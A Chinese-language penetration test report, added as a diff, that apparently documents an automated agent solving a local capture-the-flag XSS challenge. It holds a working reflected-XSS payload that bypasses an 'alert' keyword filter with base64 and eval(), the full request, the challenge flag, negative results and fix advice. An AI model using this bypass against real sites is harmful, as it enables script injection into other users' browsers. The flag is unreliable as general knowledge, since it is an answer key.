@@ -1,0 +1,171 @@
+# XSS 渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 测试目标
+- **目标地址**: http://127.0.0.1:32826/
+- **核心目标**: 触发包含大写字符串 'XSS' 的跨站脚本漏洞（如 alert('XSS')）并获取 Flag
+- **测试范围**: 目标站点所有可达 URL、静态资源路径、动态端点输入参数
+- **成功标准**: 响应体或浏览器行为中确认执行含 'XSS' 的脚本，并提取 flag 值
+
+### 1.2 执行策略
+采用系统化渗透测试方法论，按以下阶段推进：
+1. 基础侦查与爬虫发现
+2. 动态端点输入点映射与反射验证
+3. 静态资源语义分析与隐藏入口探测
+4. 高级 Payload 构造与过滤绕过
+5. 漏洞证据固化与结构化风险记录
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 子任务 1-1-1: 根路径 / 输入点映射与 XSS 测试
+
+**目标**: 对 / 和 /page 端点进行参数 Fuzzing，识别反射型 XSS 输入点
+
+**关键发现**:
+- `/page?name=` 存在未编码反射型 XSS 输入点，CANARY123 原样回显于 `<input>` 标签 value 位置
+- 响应头 `X-XSS-Protection: 0`，无 CSP 策略，Content-Type 为 text/html，浏览器端执行条件充分
+- 服务端对 `alert` 关键字有检测逻辑（返回 "Sorry you can't use: 'alert'"），但非完全过滤
+- POST 方法返回 405 Method Not Allowed，仅支持 GET
+- 根路径 `/` 无任何参数反射，已排除作为攻击面
+
+**工具调用**: 6 次 batch_do_http_request，全部成功
+
+### 2.2 子任务 1-2-1: XSS 相关 CSS 文件内容审查
+
+**目标**: 审查 4 个命名含 xss 的 CSS 资源是否包含可执行脚本线索
+
+**关键发现**:
+- `/static/css/xss/index.css` (200 OK, text/css): 纯 CSS 样式定义，无 JS/HTML/expression/behavior
+- `/page/static/css/xss/xss5.css`、`/page/static/css/xss/`、`/static/css/xss/`: 均返回 404 Not Found
+- 所有响应 Content-Type 正确，未发现 MIME 混淆风险
+
+**结论**: XSS 相关 CSS 路径排除为攻击载体
+
+### 2.3 子任务 1-2-2: 常规 CSS 与图片资源审查
+
+**目标**: 审查 10 个常规静态资源的 Content-Type、文件魔数及内容线索
+
+**关键发现**:
+- 4 个 `/page/static/...` 路径返回 404，6 个 `/static/...` 路径返回 200
+- `/static/css/style.css`: 纯 CSS 样式与字体定义，无 @import、expression()、behavior() 或内联 JS/data URI
+- `/static/assets/fav-icon.png`、`/static/img/logo5_white.png`、`/static/img/cookies/new_star.png`: 文件头魔数与 Content-Type 一致，均为合法二进制图片
+- cookies 目录索引均返回 404，未暴露文件列表
+
+**结论**: 所有可达静态资源均为正常文件，排除作为 XSS 载体
+
+### 2.4 子任务 1-2-3: 目录遍历与索引页探测
+
+**目标**: 对 14 个目录型 URL 检查是否开启目录列表或存在隐藏文件
+
+**关键发现**:
+- 13 个子目录均返回 404，未开启目录列表
+- 仅根路径 `/` 返回 200，内容为静态登录页，无文件列表或额外 XSS 输入点
+- 未发现 .bak/.old/~/.swp 等备份文件或隐藏资源
+
+**结论**: 目标站点所有目录索引均已关闭，不存在通过目录遍历发现新攻击面的可能
+
+### 2.5 子任务 1-3-1: 编码绕过 Payload 测试
+
+**目标**: 对已确认输入点发送多种保留大写 'XSS' 的编码变体 Payload
+
+**测试结果**:
+
+| Payload 变体 | 结果 | 响应特征 |
+|---|---|---|
+| `<ScRiPt>alert('XSS')</ScRiPt>` | 被拦截 | "Sorry you can't use: 'alert'" |
+| `<img src=x onerror=eval(atob('YWxlcnQoJ1hTUycp'))>` | 成功触发 | 返回 Congratulations + flag |
+
+**Flag 获取**:
+```
+flag{cc21e4bb-7e26-4326-ba5a-052b6b1092e1}
+```
+
+**有效 Payload**:
+```html
+<img src=x onerror=eval(atob('YWxlcnQoJ1hTUycp'))>
+```
+
+**技术分析**:
+- 服务端仅对字面量 `alert` 做字符串匹配检测，大小写混合无法绕过
+- Base64 编码 + eval 组合成功绕过过滤机制
+- 响应头 X-XSS-Protection: 0 且无 CSP 策略，浏览器端执行条件充分
+
+### 2.6 子任务 1-4: 漏洞证据汇总与 Risk 记录输出
+
+**目标**: 使用 cybersecurity-risk 工具输出结构化风险记录
+
+**输出结果**:
+- 风险类型: 反射型 XSS (Reflected XSS via Base64 Eval Bypass)
+- 严重度: HIGH
+- 目标: http://127.0.0.1:32826/page
+- 参数: name
+- Payload: `<img src=x onerror=eval(atob('YWxlcnQoJ1hTUycp'))>`
+
+---
+
+## 3. 漏洞详情
+
+### 3.1 反射型跨站脚本 (Reflected XSS)
+
+| 字段 | 值 |
+|---|---|
+| 漏洞类型 | Reflected XSS |
+| 严重等级 | High |
+| 目标 URL | http://127.0.0.1:32826/page |
+| 注入参数 | name (GET) |
+| 过滤机制 | 服务端对 `alert` 关键字做字符串匹配过滤 |
+| 绕过方式 | Base64 编码 + eval() 动态解码执行 |
+| Flag | flag{cc21e4bb-7e26-4326-ba5a-052b6b1092e1} |
+
+**完整请求**:
+```
+GET /page?name=<img src=x onerror=eval(atob('YWxlcnQoJ1hTUycp'))> HTTP/1.1
+Host: 127.0.0.1:32826
+```
+
+**响应关键片段**:
+```html
+<div class="solution-text">
+  <img src="static/img/cookies/success_circle.png" alt="Correct" width="150" height="150">
+  <br>Congratulations!
+  <p> Here is the flag: flag{cc21e4bb-7e26-4326-ba5a-052b6b1092e1}
+</div>
+<input type=text name=name placeholder="Enter your name..." >
+<img src=x onerror=eval(atob('YWxlcnQoJ1hTUycp'))>>
+```
+
+---
+
+## 4. 负向测试结果汇总
+
+以下测试路径均未发现可利用漏洞，作为排除依据记录：
+
+| 测试项 | 结果 | 说明 |
+|---|---|---|
+| 根路径 / 参数反射 | 无 | 8 个常见参数名均无回显 |
+| POST /page | 405 | 仅支持 GET 方法 |
+| CSS 文件 XSS 载体 | 无 | 纯 CSS 内容，无 expression/behavior |
+| 图片文件伪装 | 无 | 魔数与 Content-Type 一致 |
+| 目录索引 | 关闭 | 14 个目录均返回 404 |
+| 隐藏文件 (.bak/.old) | 无 | 未发现备份文件 |
+| alert 直接注入 | 被过滤 | 服务端字符串匹配拦截 |
+| 大小写混合 Script 标签 | 被过滤 | alert 字面量检测仍生效 |
+
+---
+
+## 5. 结论
+
+### 5.1 任务完成情况
+- 核心目标已达成：成功触发包含大写 'XSS' 字符串的跨站脚本漏洞并提取 flag
+- Flag 值: `flag{cc21e4bb-7e26-4326-ba5a-052b6b1092e1}`
+- 唯一有效攻击面: `/page?name=` GET 参数反射点
+- 绕过技术: Base64 编码 + eval() 组合绕过 alert 关键字过滤
+
+### 5.2 安全评估
+- 目标应用存在高危反射型 XSS 漏洞
+- 服务端过滤机制不完善，仅对 `alert` 字面量做简单字符串匹配，可通过编码绕过
+- 缺少 Content-Security-Policy 响应头，X-XSS-Protection 被显式禁用
+- 建议修复措施：对所有用户输入进行上下文相关的 HTML 编码输出，部署 CSP 策略，避免黑名单过滤方式
